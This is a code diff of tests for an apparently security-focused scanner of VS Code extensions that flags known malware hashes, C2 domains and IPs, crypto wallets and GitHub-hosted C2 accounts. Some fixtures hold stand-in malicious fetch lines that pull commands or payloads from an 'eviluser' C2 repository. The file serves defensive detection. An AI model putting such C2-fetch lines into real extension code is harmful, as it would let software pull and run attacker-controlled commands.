@@ -1,8 +1,11 @@
+import { extensionId } from "#internal/scanner/utils.js";
+import { extractHashes } from "#internal/scanner/extractors/hashes.js";
+import { extractIocs, isInsideLongBase64Run } from "#internal/scanner/extractors/ioc.js";
 import { makeContents as extensionContents, makeZooData } from "#internal/test-support/fixtures.js";
 import { createHash, X509Certificate } from "node:crypto";
 import { describe, expect, it } from "vitest";
 import { performance } from "node:perf_hooks";
-import type { VsixContents } from "#internal/scanner/types.js";
+import type { IocObservation, VsixContents } from "#internal/scanner/types.js";
 import {
   checkDomains,
   checkGithubC2,
@@ -10,13 +13,22 @@ import {
   checkIocs,
   checkIps,
   checkWallets,
-  isInsideLongBase64Run,
   isLikelySolanaAddress,
   isValidBitcoinAddress,
 } from "#internal/scanner/checks/ioc.js";
 
 function makeContents(files: Record<string, string>): VsixContents {
   return makeContentsWithPublisher(files, "test", "test");
+}
+
+function evidence(contents: VsixContents): {
+  extension: { id: string };
+  observations: IocObservation[];
+} {
+  return {
+    extension: { id: extensionId(contents.manifest) },
+    observations: [...extractHashes(contents), ...extractIocs(contents)],
+  };
 }
 
 function makeWalletBlob(wallet: string, pad = 600): string {
@@ -65,7 +77,7 @@ describe("checkHashes", () => {
     const actualHash = createHash("sha256").update("malicious code").digest("hex");
     knownHashes.add(actualHash);
 
-    const findings = checkHashes(contents, knownHashes);
+    const findings = checkHashes(extractHashes(contents), knownHashes);
     expect(findings.some((f) => f.id === "KNOWN_MALWARE_HASH")).toBe(true);
     expect(findings[0]?.severity).toBe("critical");
   });
@@ -76,7 +88,7 @@ describe("checkHashes", () => {
       "0000000000000000000000000000000000000000000000000000000000000000",
     ]);
 
-    const findings = checkHashes(contents, knownHashes);
+    const findings = checkHashes(extractHashes(contents), knownHashes);
     expect(findings).toHaveLength(0);
   });
 });
@@ -88,7 +100,7 @@ describe("checkDomains", () => {
     });
     const knownDomains = new Set(["evil-c2.example.com"]);
 
-    const findings = checkDomains(contents, knownDomains);
+    const findings = checkDomains(extractIocs(contents), knownDomains);
     expect(findings.some((f) => f.id === "KNOWN_C2_DOMAIN")).toBe(true);
     expect(findings[0]?.severity).toBe("critical");
     expect(findings[0]?.metadata?.["domain"]).toBe("evil-c2.example.com");
@@ -100,7 +112,7 @@ describe("checkDomains", () => {
     });
     const knownDomains = new Set(["malware.badsite.net"]);
 
-    const findings = checkDomains(contents, knownDomains);
+    const findings = checkDomains(extractIocs(contents), knownDomains);
     expect(findings.some((f) => f.id === "KNOWN_C2_DOMAIN")).toBe(true);
   });
 
@@ -110,7 +122,7 @@ describe("checkDomains", () => {
     });
     const knownDomains = new Set(["evil-c2.example.com"]);
 
-    const findings = checkDomains(contents, knownDomains);
+    const findings = checkDomains(extractIocs(contents), knownDomains);
     expect(findings).toMatchObject([{ id: "KNOWN_C2_DOMAIN", location: { file: "image.png" } }]);
   });
 
@@ -120,17 +132,18 @@ describe("checkDomains", () => {
     });
     const knownDomains = new Set(["evil-c2.example.com"]);
 
-    const findings = checkDomains(contents, knownDomains);
+    const findings = checkDomains(extractIocs(contents), knownDomains);
     expect(findings).toHaveLength(0);
   });
 
-  it("short-circuits domain scanning when no known domains are configured", () => {
+  it("skips domain matching when no known domains are configured", () => {
     const contents = makeContents({
       "large.js": "A".repeat(100_000),
     });
 
+    const observations = extractIocs(contents);
     const start = performance.now();
-    const findings = checkDomains(contents, new Set());
+    const findings = checkDomains(observations, new Set());
 
     expect(findings).toHaveLength(0);
     expect(performance.now() - start).toBeLessThan(100);
@@ -142,7 +155,7 @@ describe("checkDomains", () => {
     });
     const knownDomains = new Set(["evil-c2.example.com"]);
 
-    const findings = checkDomains(contents, knownDomains);
+    const findings = checkDomains(extractIocs(contents), knownDomains);
 
     expect(findings).toHaveLength(1);
     expect(findings[0]?.metadata?.["domain"]).toBe("evil-c2.example.com");
@@ -156,7 +169,7 @@ describe("checkIps", () => {
     });
     const knownIps = new Set(["185.234.123.45"]);
 
-    const findings = checkIps(contents, knownIps);
+    const findings = checkIps(extractIocs(contents), knownIps);
     expect(findings.some((f) => f.id === "KNOWN_C2_IP")).toBe(true);
     expect(findings[0]?.severity).toBe("critical");
     expect(findings[0]?.metadata?.["ip"]).toBe("185.234.123.45");
@@ -168,7 +181,7 @@ describe("checkIps", () => {
     });
     const knownIps = new Set(["127.0.0.1", "192.168.1.1"]);
 
-    const findings = checkIps(contents, knownIps);
+    const findings = checkIps(extractIocs(contents), knownIps);
     // These should be filtered out by isValidIp
     expect(findings).toHaveLength(0);
   });
@@ -179,16 +192,16 @@ describe("checkIps", () => {
     });
     const knownIps = new Set(["185.234.123.45"]);
 
-    const findings = checkIps(contents, knownIps);
+    const findings = checkIps(extractIocs(contents), knownIps);
     expect(findings).toHaveLength(0);
   });
 
-  it("short-circuits IP scanning when no known IPs are configured", () => {
+  it("skips IP matching when no known IPs are configured", () => {
     const contents = makeContents({
       "large.js": "8.8.8.8 ".repeat(10_000),
     });
 
-    const findings = checkIps(contents, new Set());
+    const findings = checkIps(extractIocs(contents), new Set());
 
     expect(findings).toHaveLength(0);
   });
@@ -200,7 +213,7 @@ describe("checkIps private/reserved range filtering", () => {
       "extension.js": 'const a = "0.1.2.3";',
     });
     const knownIps = new Set(["0.1.2.3"]);
-    const findings = checkIps(contents, knownIps);
+    const findings = checkIps(extractIocs(contents), knownIps);
     expect(findings).toHaveLength(0);
   });
 
@@ -209,7 +222,7 @@ describe("checkIps private/reserved range filtering", () => {
       "extension.js": 'const a = "127.0.0.1"; const b = "127.1.2.3";',
     });
     const knownIps = new Set(["127.0.0.1", "127.1.2.3"]);
-    const findings = checkIps(contents, knownIps);
+    const findings = checkIps(extractIocs(contents), knownIps);
     expect(findings).toHaveLength(0);
   });
 
@@ -218,7 +231,7 @@ describe("checkIps private/reserved range filtering", () => {
       "extension.js": 'const a = "169.254.1.1";',
     });
     const knownIps = new Set(["169.254.1.1"]);
-    const findings = checkIps(contents, knownIps);
+    const findings = checkIps(extractIocs(contents), knownIps);
     expect(findings).toHaveLength(0);
   });
 
@@ -231,7 +244,7 @@ describe("checkIps private/reserved range filtering", () => {
       ].join("\n"),
     });
     const knownIps = new Set(["172.16.0.1", "172.20.0.1", "172.31.255.255"]);
-    const findings = checkIps(contents, knownIps);
+    const findings = checkIps(extractIocs(contents), knownIps);
     expect(findings).toHaveLength(0);
   });
 
@@ -240,7 +253,7 @@ describe("checkIps private/reserved range filtering", () => {
       "extension.js": 'const a = "172.15.0.1"; const b = "172.32.0.1";',
     });
     const knownIps = new Set(["172.15.0.1", "172.32.0.1"]);
-    const findings = checkIps(contents, knownIps);
+    const findings = checkIps(extractIocs(contents), knownIps);
     expect(findings).toHaveLength(2);
   });
 
@@ -253,7 +266,7 @@ describe("checkIps private/reserved range filtering", () => {
       ].join("\n"),
     });
     const knownIps = new Set(["224.0.0.1", "239.255.255.255", "240.0.0.1"]);
-    const findings = checkIps(contents, knownIps);
+    const findings = checkIps(extractIocs(contents), knownIps);
     expect(findings).toHaveLength(0);
   });
 
@@ -262,7 +275,7 @@ describe("checkIps private/reserved range filtering", () => {
       "extension.js": 'const a = "255.255.255.255";',
     });
     const knownIps = new Set(["255.255.255.255"]);
-    const findings = checkIps(contents, knownIps);
+    const findings = checkIps(extractIocs(contents), knownIps);
     expect(findings).toHaveLength(0);
   });
 
@@ -276,7 +289,7 @@ describe("checkIps private/reserved range filtering", () => {
       ].join("\n"),
     });
     const knownIps = new Set(["8.8.8.8", "185.234.123.45", "1.1.1.1", "223.255.255.255"]);
-    const findings = checkIps(contents, knownIps);
+    const findings = checkIps(extractIocs(contents), knownIps);
     expect(findings).toHaveLength(4);
   });
 });
@@ -287,7 +300,7 @@ describe("checkWallets", () => {
       "extension.js": `const addr = "1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa";`,
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
 
     expect(findings).toHaveLength(1);
     expect(findings[0]?.id).toBe("CRYPTO_WALLET_DETECTED");
@@ -300,7 +313,7 @@ describe("checkWallets", () => {
       "extension.js": `const eth = "0x742d35Cc6634C0532925a3b844Bc9e7595f8fE42";`,
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
 
     expect(findings).toHaveLength(1);
     expect(findings[0]?.id).toBe("CRYPTO_WALLET_DETECTED");
@@ -312,11 +325,108 @@ describe("checkWallets", () => {
       "extension.js": `const sol = "BjVeAjPrSKFiingBn4vZvghsGj9KCE8AJVtbc9S8o8SC";`,
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
 
     expect(findings).toHaveLength(1);
     expect(findings[0]?.id).toBe("CRYPTO_WALLET_DETECTED");
     expect(findings[0]?.metadata?.["currency"]).toBe("SOL");
+  });
+
+  describe("npm lockfile integrity", () => {
+    const wallet = "BjVeAjPrSKFiingBn4vZvghsGj9KCE8AJVtbc9S8o8SC";
+    const digest = wallet + Buffer.alloc(64, 255).toString("base64").slice(wallet.length);
+    const integrity = "sha512-" + digest;
+    const entry = { version: "1.0.0", integrity };
+    const packages = { "node_modules/@scope/lib": entry };
+    const dependencies = { lib: { version: "2.0.0", dependencies: { child: entry } } };
+    const lock = JSON.stringify({ lockfileVersion: 3, packages });
+
+    it.each([
+      ["package-lock.json", { lockfileVersion: 1, dependencies }, 1],
+      ["npm-shrinkwrap.json", { packages, dependencies, lockfileVersion: 2 }, 2],
+      ["nested/src/package-lock.json", { lockfileVersion: 3, packages }, 1],
+    ] as const)("retains digest candidates and known-wallet alerts in %s", (file, data, count) => {
+      const live = evidence(makeContents({ [file]: JSON.stringify(data) }));
+      const saved = JSON.parse(JSON.stringify(live)) as typeof live;
+      const candidates = saved.observations.filter((o) => o.kind === "wallet-candidate");
+      expect(candidates).toHaveLength(count);
+      for (const candidate of candidates)
+        expect(candidate).toMatchObject({ value: wallet, encoded: true });
+      expect(checkWallets(saved, new Set())).toEqual([]);
+      expect(checkWallets(saved, new Set([wallet]))).toMatchObject([
+        { id: "KNOWN_MALWARE_WALLET", location: { file } },
+      ]);
+    });
+
+    it("uses the exact source span, even with Unicode and identical strings on one line", () => {
+      const text = JSON.stringify({
+        name: "🧪é",
+        lockfileVersion: 3,
+        packages,
+        metadata: { integrity },
+      });
+      const input = evidence(makeContents({ "package-lock.json": text }));
+      expect(input.observations.filter((o) => o.kind === "wallet-candidate")).toMatchObject([
+        { encoded: true, location: { column: text.indexOf(wallet) + 1 } },
+        { encoded: false, location: { column: text.lastIndexOf(wallet) + 1 } },
+      ]);
+      expect(checkWallets(input, new Set())).toMatchObject([{ id: "CRYPTO_WALLET_DETECTED" }]);
+    });
+
+    it("reports a later standalone occurrence of the same wallet at its own line", () => {
+      const text = lock.slice(0, -1) + ',\r\n"address":"' + wallet + '"}';
+      const input = evidence(makeContents({ "package-lock.json": text }));
+      expect(checkWallets(input, new Set())).toMatchObject([
+        { id: "CRYPTO_WALLET_DETECTED", location: { line: 2 } },
+      ]);
+    });
+
+    it("keeps a second match at the end of a digest and handles different wallet patterns", () => {
+      const eth = "0x742d35Cc6634C0532925a3b844Bc9e7595f8fE42";
+      const sha384 = "sha384-" + "/".repeat(64 - eth.length) + eth;
+      const text = JSON.stringify({
+        lockfileVersion: 3,
+        packages: {
+          ...packages,
+          "node_modules/other": { integrity: sha384, version: "2.0.0" },
+        },
+      });
+      const input = evidence(makeContents({ "package-lock.json": text }));
+      expect(input.observations.filter((o) => o.kind === "wallet-candidate")).toMatchObject([
+        { value: eth, encoded: true },
+        { value: wallet, encoded: true },
+      ]);
+      expect(checkWallets(input, new Set())).toEqual([]);
+    });
+
+    it.each([
+      ["a different filename", "other-package-lock.json", lock],
+      ["a different key", "package-lock.json", lock.replace("integrity", "note")],
+      ["an unrelated object", "package-lock.json", lock.replace("packages", "metadata")],
+      ["the root package", "package-lock.json", lock.replace("node_modules/@scope/lib", "")],
+      ["a missing package version", "package-lock.json", lock.replace("version", "note")],
+      ["a missing lockfile version", "package-lock.json", lock.replace("lockfileVersion", "x")],
+      ["an unsupported format", "package-lock.json", lock.replace('Version":3', 'Version":4')],
+      ["an array", "package-lock.json", JSON.stringify({ lockfileVersion: 3, packages: [entry] })],
+      ["an overwritten digest", "package-lock.json", lock.replace('=="', '==","integrity":null')],
+      ["an overwritten package table", "package-lock.json", lock.slice(0, -1) + ',"packages":{}}'],
+      [
+        "excessive nesting",
+        "package-lock.json",
+        lock.slice(0, -1) + ',"x":' + "[".repeat(128) + "]".repeat(128) + "}",
+      ],
+      ["invalid JSON after the digest", "package-lock.json", lock.slice(0, -1)],
+      ["a second JSON document", "package-lock.json", lock + "{}"],
+      ["the wrong digest size", "package-lock.json", lock.replace("sha512", "sha384")],
+      ["an unknown algorithm", "package-lock.json", lock.replace("sha512", "sha999")],
+      ["invalid padding bits", "package-lock.json", lock.replace("w==", "x==")],
+      ["missing padding", "package-lock.json", lock.replace("==", "")],
+      ["escaped digest text", "package-lock.json", lock.replace("sha512-", "\\u0073ha512-")],
+      ["extra text", "package-lock.json", lock.replace(integrity, integrity + " trailing")],
+    ])("keeps generic findings for %s", (_, file, text) => {
+      const input = evidence(makeContents({ [file]: text }));
+      expect(checkWallets(input, new Set())).toMatchObject([{ id: "CRYPTO_WALLET_DETECTED" }]);
+    });
   });
 
   it.each(["\n", "\r\n"])("ignores certificate Base64 fragments with newline %j", (newline) => {
@@ -324,7 +434,7 @@ describe("checkWallets", () => {
       "extension.js": `const pem = \`${TEST_CERTIFICATE.replaceAll("\n", newline)}\`;`,
     });
 
-    expect(checkWallets(contents, new Set())).toEqual([]);
+    expect(checkWallets(evidence(contents), new Set())).toEqual([]);
   });
 
   it("reports a wallet in auxiliary data appended to an accepted certificate", () => {
@@ -343,7 +453,7 @@ describe("checkWallets", () => {
     expect(new X509Certificate(pem).raw.equals(certificate.raw)).toBe(true);
     expect(pem).toContain(`\n${wallet}\n`);
     const findings = checkWallets(
-      makeContents({ "extension.js": `const pem = \`${pem}\`;` }),
+      evidence(makeContents({ "extension.js": `const pem = \`${pem}\`;` })),
       new Set(),
     );
     expect(findings.find((finding) => finding.metadata?.["wallet"] === wallet)).toMatchObject({
@@ -358,7 +468,7 @@ describe("checkWallets", () => {
       "extension.js": `const pem = \`${TEST_CERTIFICATE}\`;\n` + `const payout = "${wallet}";`,
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
     expect(findings).toHaveLength(1);
     expect(findings[0]?.metadata?.["wallet"]).toBe(wallet);
     expect(findings[0]?.location?.line).toBe(TEST_CERTIFICATE.split("\n").length + 1);
@@ -370,7 +480,7 @@ describe("checkWallets", () => {
       "extension.js": `const pem = \`${TEST_CERTIFICATE}\`;`,
     });
 
-    const findings = checkWallets(contents, new Set([wallet]));
+    const findings = checkWallets(evidence(contents), new Set([wallet]));
     expect(findings).toHaveLength(1);
     expect(findings[0]?.id).toBe("KNOWN_MALWARE_WALLET");
   });
@@ -381,7 +491,7 @@ describe("checkWallets", () => {
       "extension.js": `const pem = \`-----BEGIN CERTIFICATE-----\n${wallet}\n-----END CERTIFICATE-----\`;`,
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
     expect(findings).toHaveLength(1);
     expect(findings[0]?.metadata?.["wallet"]).toBe(wallet);
   });
@@ -393,7 +503,7 @@ describe("checkWallets", () => {
     });
     const knownWallets = new Set([knownWallet]);
 
-    const findings = checkWallets(contents, knownWallets);
+    const findings = checkWallets(evidence(contents), knownWallets);
 
     expect(findings).toHaveLength(1);
     expect(findings[0]?.id).toBe("KNOWN_MALWARE_WALLET");
@@ -406,7 +516,7 @@ describe("checkWallets", () => {
       "image.png": "1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa",
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
 
     expect(findings).toHaveLength(0);
   });
@@ -428,7 +538,7 @@ describe("checkIocs", () => {
       const contents = makeContents({});
       contents.files.set(file, bytes);
       const findings = checkIocs(
-        contents,
+        evidence(contents),
         makeZooData({
           domains: new Set(["evil.example.com"]),
           ips: new Set(["185.234.123.45"]),
@@ -452,7 +562,7 @@ describe("checkIocs", () => {
       ips: new Set(["185.234.123.45"]),
     });
 
-    const findings = checkIocs(contents, zooData);
+    const findings = checkIocs(evidence(contents), zooData);
     expect(findings.some((f) => f.id === "KNOWN_C2_DOMAIN")).toBe(true);
     expect(findings.some((f) => f.id === "KNOWN_C2_IP")).toBe(true);
   });
@@ -467,7 +577,7 @@ describe("checkIocs", () => {
       hashes: new Set(["0000000000000000000000000000000000000000000000000000000000000000"]),
     });
 
-    const findings = checkIocs(contents, zooData);
+    const findings = checkIocs(evidence(contents), zooData);
     expect(findings).toHaveLength(0);
   });
 });
@@ -607,7 +717,7 @@ describe("checkWallets BTC validation", () => {
       "extension.js": 'const wallet = "1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNb";',
     });
 
-    expect(checkWallets(contents, new Set())).toEqual([]);
+    expect(checkWallets(evidence(contents), new Set())).toEqual([]);
   });
 
   it("filters out garbage Base58 substrings in minified JS", () => {
@@ -619,7 +729,7 @@ describe("checkWallets BTC validation", () => {
         'const z = "33BAQEBAQEBAQEBAQEAgAAAAAAAAQK";',
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
 
     expect(findings).toHaveLength(0);
   });
@@ -631,7 +741,7 @@ describe("checkWallets BTC validation", () => {
         'const garbage = "1AAAAAAAAAAACAAAAAAAAAAAAAAQP";',
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
 
     expect(findings).toHaveLength(1);
     expect(findings[0]?.metadata?.["currency"]).toBe("BTC");
@@ -666,7 +776,7 @@ describe("checkWallets base64 runs", () => {
     const padding = "A".repeat(length - btc.length - 2);
     const contents = makeContents({ "extension.js": `const data = "${padding}+${btc}/";` });
 
-    expect(checkWallets(contents, new Set())).toHaveLength(expected);
+    expect(checkWallets(evidence(contents), new Set())).toHaveLength(expected);
   });
 
   it("skips matches inside a long base64 run", () => {
@@ -674,7 +784,7 @@ describe("checkWallets base64 runs", () => {
       "extension.js": `const wasm = ${makeWalletBlob(btc)};const w2 = ${makeWalletBlob(sol)};`,
     });
 
-    expect(checkWallets(contents, new Set())).toHaveLength(0);
+    expect(checkWallets(evidence(contents), new Set())).toHaveLength(0);
   });
 
   it("still detects matches in a short base64 run", () => {
@@ -682,7 +792,7 @@ describe("checkWallets base64 runs", () => {
       "extension.js": `const data = ${makeWalletBlob(btc, 100)};`,
     });
 
-    expect(checkWallets(contents, new Set())).toHaveLength(1);
+    expect(checkWallets(evidence(contents), new Set())).toHaveLength(1);
   });
 
   it("still detects addresses in a string literal or URL next to a blob", () => {
@@ -693,7 +803,7 @@ describe("checkWallets base64 runs", () => {
         `const u = "https://explorer.example/address/${sol}/tx";`,
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
 
     expect(findings.map((f) => f.metadata?.["currency"])).toEqual(["BTC", "SOL"]);
   });
@@ -703,7 +813,7 @@ describe("checkWallets base64 runs", () => {
       "extension.js": `const wasm = ${makeWalletBlob(btc)};\nconst a = "${btc}";`,
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
 
     expect(findings).toHaveLength(1);
     expect(findings[0]?.metadata?.["wallet"]).toBe(btc);
@@ -715,7 +825,7 @@ describe("checkWallets base64 runs", () => {
       "extension.js": `const wasm = ${makeWalletBlob(sol)};`,
     });
 
-    const findings = checkWallets(contents, new Set([sol]));
+    const findings = checkWallets(evidence(contents), new Set([sol]));
 
     expect(findings).toHaveLength(1);
     expect(findings[0]?.id).toBe("KNOWN_MALWARE_WALLET");
@@ -728,7 +838,7 @@ describe("checkWallets known-wallet precedence", () => {
     (wallet) => {
       const contents = makeContents({ "extension.js": `const data = ${makeWalletBlob(wallet)};` });
 
-      const findings = checkWallets(contents, new Set([wallet]));
+      const findings = checkWallets(evidence(contents), new Set([wallet]));
 
       expect(findings).toHaveLength(1);
       expect(findings[0]).toMatchObject({
@@ -747,7 +857,7 @@ describe("checkWallets known-wallet precedence", () => {
       "other.js": `const wallet = "${wallet}";`,
     });
 
-    const findings = checkWallets(contents, new Set([wallet]));
+    const findings = checkWallets(evidence(contents), new Set([wallet]));
 
     expect(findings.map(({ id, location }) => ({ id, location }))).toEqual([
       { id: "KNOWN_MALWARE_WALLET", location: { file: "extension.js", line: 1 } },
@@ -767,7 +877,7 @@ describe("checkWallets blockchain allowlist", () => {
     );
     const allowlist = new Set(["JuanBlanco.solidity"]);
 
-    const findings = checkWallets(contents, new Set(), allowlist);
+    const findings = checkWallets(evidence(contents), new Set(), allowlist);
 
     expect(findings).toHaveLength(0);
   });
@@ -782,7 +892,7 @@ describe("checkWallets blockchain allowlist", () => {
     );
     const allowlist = new Set(["JuanBlanco.solidity"]);
 
-    const findings = checkWallets(contents, new Set(), allowlist);
+    const findings = checkWallets(evidence(contents), new Set(), allowlist);
 
     expect(findings).toHaveLength(1);
     expect(findings[0]?.id).toBe("CRYPTO_WALLET_DETECTED");
@@ -797,7 +907,7 @@ describe("checkWallets blockchain allowlist", () => {
       "extension",
     );
 
-    const findings = checkWallets(contents, new Set(), undefined);
+    const findings = checkWallets(evidence(contents), new Set(), undefined);
 
     expect(findings).toHaveLength(1);
   });
@@ -812,7 +922,7 @@ describe("checkWallets SOL validation", () => {
       `,
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
 
     // Should not flag any of these as SOL wallets
     expect(findings).toHaveLength(0);
@@ -823,7 +933,7 @@ describe("checkWallets SOL validation", () => {
       "extension.js": `const wallet = "FvGoyLXBSPu2pwx788zuWdCtWX7Hy9mwk";`,
     });
 
-    const findings = checkWallets(contents, new Set());
+    const findings = checkWallets(evidence(contents), new Set());
 
     expect(findings).toHaveLength(1);
     expect(findings[0]?.metadata?.["currency"]).toBe("SOL");
@@ -836,7 +946,7 @@ describe("checkGithubC2", () => {
       "extension.js": 'fetch("https://github.com/evil/repo")',
     });
 
-    const findings = checkGithubC2(contents, new Set());
+    const findings = checkGithubC2(extractIocs(contents), new Set());
     expect(findings).toHaveLength(0);
   });
 
@@ -845,7 +955,7 @@ describe("checkGithubC2", () => {
       "extension.js": 'const url = "https://github.com/eviluser/c2repo/raw/main/cmd.txt";',
     });
 
-    const findings = checkGithubC2(contents, new Set(["eviluser"]));
+    const findings = checkGithubC2(extractIocs(contents), new Set(["eviluser"]));
     expect(findings).toHaveLength(1);
     expect(findings[0]?.id).toBe("KNOWN_GITHUB_C2");
     expect(findings[0]?.severity).toBe("critical");
@@ -858,7 +968,7 @@ describe("checkGithubC2", () => {
       "extension.js": 'fetch("https://api.github.com/repos/eviluser/c2/contents/cmd")',
     });
 
-    const findings = checkGithubC2(contents, new Set(["eviluser"]));
+    const findings = checkGithubC2(extractIocs(contents), new Set(["eviluser"]));
     expect(findings).toHaveLength(1);
     expect(findings[0]?.metadata?.["matched"]).toBe("api.github.com/repos/eviluser/");
   });
@@ -868,7 +978,7 @@ describe("checkGithubC2", () => {
       "extension.js": 'fetch("https://raw.githubusercontent.com/eviluser/c2/main/payload")',
     });
 
-    const findings = checkGithubC2(contents, new Set(["eviluser"]));
+    const findings = checkGithubC2(extractIocs(contents), new Set(["eviluser"]));
     expect(findings).toHaveLength(1);
     expect(findings[0]?.metadata?.["matched"]).toBe("raw.githubusercontent.com/eviluser/");
   });
@@ -878,7 +988,7 @@ describe("checkGithubC2", () => {
       "extension.js": 'fetch("https://github.com/legitimateuser/repo")',
     });
 
-    const findings = checkGithubC2(contents, new Set(["eviluser"]));
+    const findings = checkGithubC2(extractIocs(contents), new Set(["eviluser"]));
     expect(findings).toHaveLength(0);
   });
 
@@ -889,7 +999,7 @@ describe("checkGithubC2", () => {
 
     // Trailing slash in pattern prevents partial match:
     // pattern is "github.com/eviluser/" but content has "github.com/eviluserbot/"
-    const findings = checkGithubC2(contents, new Set(["eviluser"]));
+    const findings = checkGithubC2(extractIocs(contents), new Set(["eviluser"]));
     expect(findings).toHaveLength(0);
   });
 
@@ -898,7 +1008,7 @@ describe("checkGithubC2", () => {
       "image.png": "https://github.com/eviluser/c2repo/",
     });
 
-    const findings = checkGithubC2(contents, new Set(["eviluser"]));
+    const findings = checkGithubC2(extractIocs(contents), new Set(["eviluser"]));
     expect(findings).toMatchObject([{ id: "KNOWN_GITHUB_C2", location: { file: "image.png" } }]);
   });
 
@@ -911,7 +1021,7 @@ describe("checkGithubC2", () => {
       ].join("\n"),
     });
 
-    const findings = checkGithubC2(contents, new Set(["eviluser"]));
+    const findings = checkGithubC2(extractIocs(contents), new Set(["eviluser"]));
     expect(findings).toHaveLength(1);
     expect(findings[0]?.location?.line).toBe(3);
   });
@@ -927,7 +1037,7 @@ describe("checkGithubC2", () => {
 
     // The break ensures only the first matching pattern
     // produces a finding per account per file
-    const findings = checkGithubC2(contents, new Set(["eviluser"]));
+    const findings = checkGithubC2(extractIocs(contents), new Set(["eviluser"]));
     expect(findings).toHaveLength(1);
   });
 
@@ -939,7 +1049,7 @@ describe("checkGithubC2", () => {
       ].join("\n"),
     });
 
-    const findings = checkGithubC2(contents, new Set(["attacker1", "attacker2"]));
+    const findings = checkGithubC2(extractIocs(contents), new Set(["attacker1", "attacker2"]));
     expect(findings).toHaveLength(2);
   });
 });
